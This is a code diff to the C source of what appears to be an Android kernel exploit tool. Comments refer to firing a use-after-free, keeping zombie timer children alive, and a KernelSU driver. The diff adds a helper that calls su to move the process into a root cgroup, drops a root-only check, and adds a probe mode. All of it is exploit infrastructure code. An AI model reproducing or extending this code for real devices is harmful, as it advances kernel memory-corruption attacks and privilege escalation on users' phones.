@@ -1466,6 +1466,51 @@ static int read_unified_cgroup(char *path, size_t capacity)
     return found ? 0 : -1;
 }
 
+/* The BZK6 KernelSU driver can be live while its direct grant ioctl refuses
+ * the Shizuku shell UID.  The selected Manager may still authorize su -c for
+ * that UID.  Move this exact parent PID from a short-lived root child so the
+ * unreaped timer children remain attached to their living parent. */
+static int move_holder_with_su(pid_t holder)
+{
+    char command[128];
+    pid_t child;
+    int status;
+
+    if (snprintf(command, sizeof(command),
+                 "printf %ld > /sys/fs/cgroup/system/uid_0/cgroup.procs",
+                 (long)holder) >= (int)sizeof(command))
+    {
+        errno = EOVERFLOW;
+        return -1;
+    }
+    child = fork();
+    if (child < 0)
+        return -1;
+    if (child == 0)
+    {
+        execl("/system/bin/su", "su", "-c", command, (char *)NULL);
+        _exit(127);
+    }
+    for (int i = 0; i < 50; i++)
+    {
+        pid_t done = waitpid(child, &status, WNOHANG);
+        if (done == child)
+        {
+            if (WIFEXITED(status) && WEXITSTATUS(status) == 0)
+                return 0;
+            errno = EACCES;
+            return -1;
+        }
+        if (done < 0)
+            return -1;
+        usleep(100000);
+    }
+    kill(child, SIGKILL);
+    (void)waitpid(child, &status, 0);
+    errno = ETIMEDOUT;
+    return -1;
+}
+
 static int detach_held_zombies_from_adbd(void)
 {
     static const char safe_group[] = "/system/uid_0";
@@ -1478,29 +1523,32 @@ static int detach_held_zombies_from_adbd(void)
 
     if (!g_held)
         return 0;
-    if (getuid() != 0 || geteuid() != 0)
-    {
-        errno = EPERM;
-        goto failed;
-    }
     if (read_unified_cgroup(before, sizeof(before)))
         goto failed;
     if (strcmp(before, safe_group))
     {
-        length = snprintf(pid, sizeof(pid), "%ld\n", (long)getpid());
-        if (length <= 0 || length >= (int)sizeof(pid))
-            goto failed;
-        fd = open(safe_procs, O_WRONLY | O_CLOEXEC);
-        if (fd < 0)
-            goto failed;
-        if (write_nointr(fd, pid, (size_t)length) != length)
+        if (geteuid() != 0)
         {
-            saved_errno = errno;
-            close(fd);
-            errno = saved_errno;
-            goto failed;
+            if (move_holder_with_su(getpid()))
+                goto failed;
         }
-        close(fd);
+        else
+        {
+            length = snprintf(pid, sizeof(pid), "%ld\n", (long)getpid());
+            if (length <= 0 || length >= (int)sizeof(pid))
+                goto failed;
+            fd = open(safe_procs, O_WRONLY | O_CLOEXEC);
+            if (fd < 0)
+                goto failed;
+            if (write_nointr(fd, pid, (size_t)length) != length)
+            {
+                saved_errno = errno;
+                close(fd);
+                errno = saved_errno;
+                goto failed;
+            }
+            close(fd);
+        }
     }
     if (read_unified_cgroup(after, sizeof(after)) ||
         strcmp(after, safe_group))
@@ -1521,7 +1569,7 @@ failed:
 
 static void park_forever(const char *why)
 {
-    if (g_held && getuid() == 0)
+    if (g_held && geteuid() == 0)
         (void)detach_held_zombies_from_adbd();
     logf("[!] %s -- parking without reap (zombie held)\n", why);
     fflush(stdout);
@@ -3817,6 +3865,12 @@ int main(int argc, char **argv)
              "target_gid=%ld mode=%#o\n", path, (long)st.st_uid,
              (long)st.st_gid, st.st_mode & 07777);
         return 0;
+    }
+    if (argc > 1 && !strcmp(argv[1], "cgroupmovecheck"))
+    {
+        /* Benign short-lived probe: no timer is created and no UAF is fired. */
+        g_held = 1;
+        return detach_held_zombies_from_adbd() == 0 ? 0 : 1;
     }
     if (argc > 1 && !strcmp(argv[1], "pincheck"))
         return marker_pin_check();
